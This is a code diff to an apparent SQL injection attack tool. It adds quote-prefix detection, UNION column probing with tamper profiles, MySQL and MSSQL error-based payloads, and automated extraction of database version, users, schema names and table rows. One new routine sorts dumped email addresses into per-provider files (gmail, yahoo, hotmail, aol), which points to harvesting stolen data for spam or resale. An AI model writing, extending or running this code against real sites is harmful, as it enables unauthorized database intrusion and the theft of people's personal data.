@@ -82,6 +82,29 @@ class UnionSQLiScanner:
 
         return False, None
 
+    def detect_quote_prefix(
+        self,
+        url: str,
+        method: str = "GET",
+        post_data: Optional[Dict[str, str]] = None,
+        post_param: Optional[str] = None,
+        encode_b64: bool = False,
+    ) -> str:
+        base_resp = self._send(url, "", method, post_data, post_param, encode_b64)
+        if base_resp.error:
+            return ""
+        quote_resp = self._send(url, "'", method, post_data, post_param, encode_b64)
+        comment_resp = self._send(url, "'--+", method, post_data, post_param, encode_b64)
+        if quote_resp.error or comment_resp.error:
+            return ""
+        comment_sim = difflib.SequenceMatcher(None, base_resp.text, comment_resp.text).ratio()
+        quote_sim = difflib.SequenceMatcher(None, base_resp.text, quote_resp.text).ratio()
+        if comment_sim >= 0.95 and (
+            PayloadRegistry.detect_sql_error(quote_resp.text) or quote_sim < 0.95
+        ):
+            return "'"
+        return ""
+
     def find_column_count(
         self,
         url: str,
@@ -89,13 +112,14 @@ class UnionSQLiScanner:
         post_data: Optional[Dict[str, str]] = None,
         post_param: Optional[str] = None,
         encode_b64: bool = False,
+        quote_prefix: str = "",
     ) -> Optional[int]:
-        base_resp = self._send(url, "+order+by+1--+", method, post_data, post_param, encode_b64)
+        base_resp = self._send(url, f"{quote_prefix}+order+by+1--+", method, post_data, post_param, encode_b64)
         if base_resp.error or PayloadRegistry.detect_sql_error(base_resp.text):
             return None
 
         for col in range(self.m.config.order_start, self.m.config.max_columns + 1):
-            resp = self._send(url, f"+order+by+{col}--+", method, post_data, post_param, encode_b64)
+            resp = self._send(url, f"{quote_prefix}+order+by+{col}--+", method, post_data, post_param, encode_b64)
             if PayloadRegistry.detect_sql_error(resp.text) or (
                 difflib.SequenceMatcher(None, base_resp.text, resp.text).ratio() < 0.85
             ):
@@ -110,19 +134,113 @@ class UnionSQLiScanner:
         post_data: Optional[Dict[str, str]] = None,
         post_param: Optional[str] = None,
         encode_b64: bool = False,
+        quote_prefix: str = "",
     ) -> Tuple[Optional[TamperProfile], List[int]]:
-        cols = [f"concat({MARKER_HEX},{i})" for i in range(1, col_count + 1)]
-        col_expr = ",".join(cols)
+        marker_sets = [
+            [f"0x{(MARKER_TEXT + str(i)).encode().hex()}" for i in range(1, col_count + 1)],
+            [f"concat({MARKER_HEX},{i})" for i in range(1, col_count + 1)],
+            [f"'{MARKER_TEXT}{i}'" for i in range(1, col_count + 1)],
+        ]
+        profiles = PayloadRegistry.get_tamper_profiles()
 
-        for profile in PayloadRegistry.get_tamper_profiles():
-            suffix = f"{profile.union_prefix}{col_expr}--+"
-            resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
-            if resp.error:
-                continue
-            matches = re.findall(rf"{MARKER_TEXT}(\d+)", resp.text)
-            if matches:
-                return profile, sorted({int(m) for m in matches})
+        for cols in marker_sets:
+            col_expr = ",".join(cols)
+            for profile in profiles:
+                suffix = f"{quote_prefix}{profile.union_prefix}{col_expr}--+"
+                resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
+                if resp.error:
+                    continue
+                matches = re.findall(rf"{MARKER_TEXT}(\d+)", resp.text)
+                if matches:
+                    return profile, sorted({int(m) for m in matches})
+
+        # Fallback: probe one column at a time with NULLs to avoid strict type-mismatch errors (e.g. MSSQL/PostgreSQL)
+        for profile in profiles[:2]:
+            found: List[int] = []
+            for idx in range(1, col_count + 1):
+                cols = [f"'{MARKER_TEXT}{idx}'" if i == idx else "NULL" for i in range(1, col_count + 1)]
+                suffix = f"{quote_prefix}{profile.union_prefix}{','.join(cols)}--+"
+                resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
+                if not resp.error and f"{MARKER_TEXT}{idx}" in resp.text:
+                    found.append(idx)
+            if found:
+                return profile, found
         return None, []
+
+    def _inject_union_expr(
+        self,
+        url: str,
+        col_count: int,
+        inject_col: int,
+        profile: TamperProfile,
+        expr: str,
+        method: str = "GET",
+        post_data: Optional[Dict[str, str]] = None,
+        post_param: Optional[str] = None,
+        encode_b64: bool = False,
+        quote_prefix: str = "",
+        filler: str = "1",
+    ) -> str:
+        cols = [expr if i == inject_col else (str(i) if filler == "i" else filler) for i in range(1, col_count + 1)]
+        suffix = f"{quote_prefix}{profile.union_prefix}{','.join(cols)}--+"
+        resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
+        return "" if resp.error else resp.text
+
+    def extract_db_info(
+        self,
+        url: str,
+        col_count: int,
+        inject_col: int,
+        profile: TamperProfile,
+        method: str = "GET",
+        post_data: Optional[Dict[str, str]] = None,
+        post_param: Optional[str] = None,
+        encode_b64: bool = False,
+        quote_prefix: str = "",
+    ) -> Dict[str, str]:
+        exprs = [
+            "concat(0x3c6c693e,version(),0x3a3a,database(),0x3a3a,user(),0x3c2f6c693e)",
+            "CHAR(60)+CHAR(108)+CHAR(105)+CHAR(62)+CAST(@@version AS varchar(200))+CHAR(58)+CHAR(58)+CAST(db_name() AS varchar(120))+CHAR(58)+CHAR(58)+CAST(system_user AS varchar(120))+CHAR(60)+CHAR(47)+CHAR(108)+CHAR(105)+CHAR(62)",
+        ]
+        for expr in exprs:
+            for filler in ("i", "NULL"):
+                body = self._inject_union_expr(
+                    url, col_count, inject_col, profile, expr,
+                    method, post_data, post_param, encode_b64, quote_prefix, filler=filler,
+                )
+                if not body:
+                    continue
+                m = re.search(r"<li>([^<]+::[^<]+::[^<]+)</li>", body, re.IGNORECASE)
+                if m:
+                    ver, db, usr = m.group(1).split("::", 2)
+                    return {"version": ver.strip(), "database": db.strip(), "user": usr.strip()}
+        return {}
+
+    def extract_databases(
+        self,
+        url: str,
+        col_count: int,
+        inject_col: int,
+        profile: TamperProfile,
+        method: str = "GET",
+        post_data: Optional[Dict[str, str]] = None,
+        post_param: Optional[str] = None,
+        encode_b64: bool = False,
+        quote_prefix: str = "",
+    ) -> List[str]:
+        for query in PayloadRegistry.SCHEMA_QUERIES:
+            body = self._inject_union_expr(
+                url, col_count, inject_col, profile, query,
+                method, post_data, post_param, encode_b64, quote_prefix, filler="i",
+            )
+            if not body:
+                continue
+            normalized = body.replace("&lt;li&gt;", "<li>")
+            items = re.findall(r"<li>([^<,]+)", normalized, re.IGNORECASE)
+            cleaned = [item.strip() for item in items if item.strip()]
+            if cleaned:
+                return list(dict.fromkeys(cleaned))
+        return []
 
     def extract_dios(
         self,
@@ -134,19 +252,19 @@ class UnionSQLiScanner:
         post_data: Optional[Dict[str, str]] = None,
         post_param: Optional[str] = None,
         encode_b64: bool = False,
+        quote_prefix: str = "",
     ) -> List[str]:
         for template in PayloadRegistry.DIOS_TEMPLATES:
-            cols = [
-                template if i == inject_col else str(i)
-                for i in range(1, col_count + 1)
-            ]
-            suffix = f"{profile.union_prefix}{','.join(cols)}--+"
-            resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
-            if resp.error:
+            body = self._inject_union_expr(
+                url, col_count, inject_col, profile, template,
+                method, post_data, post_param, encode_b64, quote_prefix, filler="i",
+            )
+            if not body:
                 continue
-            items = re.findall(r"<li>([^<]+::[^<]+)", resp.text, re.IGNORECASE)
+            normalized = body.replace("&lt;li&gt;", "<li>")
+            items = re.findall(r"<li>([^<]+::[^<]+)", normalized, re.IGNORECASE)
             if items:
-                return list(dict.fromkeys(items))
+                return list(dict.fromkeys(item.strip() for item in items if item.strip()))
         return []
 
     def dump_table_columns(
@@ -161,53 +279,96 @@ class UnionSQLiScanner:
         post_data: Optional[Dict[str, str]] = None,
         post_param: Optional[str] = None,
         encode_b64: bool = False,
+        quote_prefix: str = "",
     ) -> List[str]:
         """Dump rows for specific columns from a table using UNION SELECT."""
         col_expr = ",0x3a,".join(columns)
         for template in PayloadRegistry.DUMP_TEMPLATES:
             expr = template.format(table=table, columns=col_expr)
-            cols = [expr if i == inject_col else str(i) for i in range(1, col_count + 1)]
-            suffix = f"{profile.union_prefix}{','.join(cols)}--+"
-            resp = self._send(url, suffix, method, post_data, post_param, encode_b64)
-            if resp.error:
+            body = self._inject_union_expr(
+                url, col_count, inject_col, profile, expr,
+                method, post_data, post_param, encode_b64, quote_prefix, filler="i",
+            )
+            if not body:
                 continue
-            rows = re.findall(r"<li>([^<]+)", resp.text, re.IGNORECASE)
+            normalized = body.replace("&lt;li&gt;", "<li>")
+            rows = re.findall(r"<li>([^<]+)", normalized, re.IGNORECASE)
             if rows:
                 return list(dict.fromkeys(r.strip() for r in rows if r.strip()))
         return []
 
 
 class ErrorSQLiScanner:
-    """Reusable Error-Based SQLi scanner (extractvalue / updatexml / rand)."""
+    """Reusable Error-Based SQLi scanner (extractvalue / updatexml / rand / MSSQL convert)."""
 
     def __init__(self, module: "SQLiModule") -> None:
         self.m = module
 
+    def _probe_expr(self, url: str, expr: str, templates: Optional[List[str]] = None) -> Tuple[Optional[str], Optional[str]]:
+        for tmpl in (templates or list(PayloadRegistry.ERROR_BASED_PAYLOADS)):
+            payload = tmpl.format(expr=expr)
+            resp = self.m.http.get(f"{url}{payload}")
+            if resp.error:
+                continue
+            match = re.search(r"~([^~]{1,200})~", resp.text)
+            if match:
+                return match.group(1).strip(), tmpl
+        return None, None
+
     def scan(self, url: str) -> List[Finding]:
         findings: List[Finding] = []
-        expressions = {
-            "version": "version()",
-            "database": "database()",
-            "user": "user()",
-        }
-        for label, expr in expressions.items():
-            for tmpl in PayloadRegistry.ERROR_BASED_PAYLOADS:
-                payload = tmpl.format(expr=expr)
-                resp = self.m.http.get(f"{url}{payload}")
-                if resp.error:
-                    continue
-                match = re.search(r"~([^~]{1,120})~", resp.text)
-                if match:
+        dialects = [
+            (
+                "mysql",
+                {
+                    "version": "version()",
+                    "database": "database()",
+                    "user": "user()",
+                    "databases": "SELECT GROUP_CONCAT(schema_name) FROM information_schema.schemata",
+                    "tables": "SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=database()",
+                },
+            ),
+            (
+                "mssql",
+                {
+                    "version": "@@version",
+                    "database": "db_name()",
+                    "user": "system_user",
+                    "databases": "SELECT TOP 1 name FROM master..sysdatabases WHERE dbid>4",
+                    "tables": "SELECT TOP 1 table_name FROM information_schema.tables",
+                },
+            ),
+        ]
+
+        working_tmpl: Optional[str] = None
+        for _, expr_map in dialects:
+            templates = [working_tmpl] if working_tmpl else None
+            val, tmpl = self._probe_expr(url, expr_map["version"], templates)
+            if not val or not tmpl:
+                continue
+            working_tmpl = tmpl
+            findings.append(
+                Finding(
+                    category="sqli_error_based",
+                    target=url,
+                    detail=f"version: {val}",
+                    severity=Severity.HIGH,
+                    payload=tmpl.format(expr=expr_map["version"]),
+                )
+            )
+            for label in ("database", "user", "databases", "tables"):
+                extra_val, _ = self._probe_expr(url, expr_map[label], [working_tmpl])
+                if extra_val:
                     findings.append(
                         Finding(
                             category="sqli_error_based",
                             target=url,
-                            detail=f"{label}: {match.group(1)}",
+                            detail=f"{label}: {extra_val}",
                             severity=Severity.HIGH,
-                            payload=payload,
+                            payload=working_tmpl.format(expr=expr_map[label]),
                         )
                     )
-                    break
+            break
         return findings
 
 
@@ -221,6 +382,25 @@ class SQLiModule(BaseModule):
         super().__init__(config, http_client, reporter, ui)
         self.union_scanner = UnionSQLiScanner(self)
         self.error_scanner = ErrorSQLiScanner(self)
+
+    def _save_email_buckets(self, rows: List[str], host: str) -> None:
+        buckets: Dict[str, List[str]] = {}
+        for row in rows:
+            if "@" not in row:
+                continue
+            lower = row.lower()
+            if "@gmail." in lower:
+                buckets.setdefault("emails_gmail.txt", []).append(row)
+            elif "@yahoo." in lower:
+                buckets.setdefault("emails_yahoo.txt", []).append(row)
+            elif "@hotmail." in lower or "@outlook." in lower or "@live." in lower:
+                buckets.setdefault("emails_hotmail.txt", []).append(row)
+            elif "@aol." in lower:
+                buckets.setdefault("emails_aol.txt", []).append(row)
+            else:
+                buckets.setdefault("emails_other.txt", []).append(row)
+        for fname, items in buckets.items():
+            self.reporter.save_lines(fname, items, host=host)
 
     def _discover_param_urls(self, base_url: str, max_links: int = 20) -> List[str]:
         """Auto-discover parameterized links when a base URL without query params is provided."""
@@ -314,22 +494,32 @@ class SQLiModule(BaseModule):
                     )
                 )
 
-                cols = self.union_scanner.find_column_count(
+                quote_prefix = self.union_scanner.detect_quote_prefix(
                     url, method, post_data, post_param, encode_b64
                 )
+                cols = self.union_scanner.find_column_count(
+                    url, method, post_data, post_param, encode_b64, quote_prefix=quote_prefix
+                )
+                if not cols and quote_prefix == "":
+                    cols = self.union_scanner.find_column_count(
+                        url, method, post_data, post_param, encode_b64, quote_prefix="'"
+                    )
+                    if cols:
+                        quote_prefix = "'"
+
                 if not cols:
                     self.ui.warning(f"Could not determine column count for {url}")
-                    if mode == "auto" and method.upper() == "GET" and not encode_b64:
+                    if mode in ("auto", "union") and method.upper() == "GET" and not encode_b64:
                         for f in self.error_scanner.scan(url):
                             agg_result.add_finding(f)
                     continue
 
                 profile, inj_cols = self.union_scanner.find_injectable_columns(
-                    url, cols, method, post_data, post_param, encode_b64
+                    url, cols, method, post_data, post_param, encode_b64, quote_prefix=quote_prefix
                 )
                 if not profile or not inj_cols:
                     self.ui.warning(f"Columns={cols}, but no reflected UNION column found.")
-                    if mode == "auto" and method.upper() == "GET" and not encode_b64:
+                    if mode in ("auto", "union") and method.upper() == "GET" and not encode_b64:
                         for f in self.error_scanner.scan(url):
                             agg_result.add_finding(f)
                     continue
@@ -338,17 +528,44 @@ class SQLiModule(BaseModule):
                     Finding(
                         category="sqli_union",
                         target=url,
-                        detail=f"Columns={cols}, Injectable={inj_cols}, Tamper={profile.name}",
+                        detail=f"Columns={cols}, Injectable={inj_cols}, Tamper={profile.name}, Quote={quote_prefix or 'none'}",
                         severity=Severity.HIGH,
-                        payload=profile.union_prefix,
+                        payload=f"{quote_prefix}{profile.union_prefix}",
                     )
                 )
 
+                host = self.reporter.extract_host(url)
+                db_info = self.union_scanner.extract_db_info(
+                    url, cols, inj_cols[0], profile, method, post_data, post_param, encode_b64, quote_prefix=quote_prefix
+                )
+                if db_info:
+                    agg_result.add_finding(
+                        Finding(
+                            category="sqli_db_info",
+                            target=url,
+                            detail=f"DB={db_info['database']} | User={db_info['user']} | Version={db_info['version']}",
+                            severity=Severity.HIGH,
+                        )
+                    )
+
+                databases = self.union_scanner.extract_databases(
+                    url, cols, inj_cols[0], profile, method, post_data, post_param, encode_b64, quote_prefix=quote_prefix
+                )
+                if databases:
+                    self.reporter.save_lines("databases.txt", databases, host=host)
+                    agg_result.add_finding(
+                        Finding(
+                            category="sqli_databases",
+                            target=url,
+                            detail=f"Databases ({len(databases)}): {', '.join(databases[:10])}",
+                            severity=Severity.HIGH,
+                        )
+                    )
+
                 dios_items = self.union_scanner.extract_dios(
-                    url, cols, inj_cols[0], profile, method, post_data, post_param, encode_b64
+                    url, cols, inj_cols[0], profile, method, post_data, post_param, encode_b64, quote_prefix=quote_prefix
                 )
                 if dios_items:
-                    host = self.reporter.extract_host(url)
                     self.reporter.save_lines("schema_dump.txt", dios_items, host=host)
                     agg_result.add_finding(
                         Finding(
@@ -369,11 +586,12 @@ class SQLiModule(BaseModule):
                         for tbl, tbl_cols in grouped.items():
                             rows = self.union_scanner.dump_table_columns(
                                 url, cols, inj_cols[0], profile, tbl, tbl_cols[:4],
-                                method, post_data, post_param, encode_b64,
+                                method, post_data, post_param, encode_b64, quote_prefix=quote_prefix,
                             )
                             if rows:
                                 safe_tbl = self.reporter._safe_filename(tbl, fallback="table")
                                 self.reporter.save_lines(f"dump_{safe_tbl}.txt", rows, host=host)
+                                self._save_email_buckets(rows, host)
                                 agg_result.add_finding(
                                     Finding(
                                         category="sqli_data_dump",
@@ -386,12 +604,13 @@ class SQLiModule(BaseModule):
                 if dump_table and dump_columns:
                     rows = self.union_scanner.dump_table_columns(
                         url, cols, inj_cols[0], profile, dump_table, dump_columns,
-                        method, post_data, post_param, encode_b64,
+                        method, post_data, post_param, encode_b64, quote_prefix=quote_prefix,
                     )
                     if rows:
                         host = self.reporter.extract_host(url)
                         safe_tbl = self.reporter._safe_filename(dump_table, fallback="table")
                         self.reporter.save_lines(f"dump_{safe_tbl}.txt", rows, host=host)
+                        self._save_email_buckets(rows, host)
                         agg_result.add_finding(
                             Finding(
                                 category="sqli_data_dump",
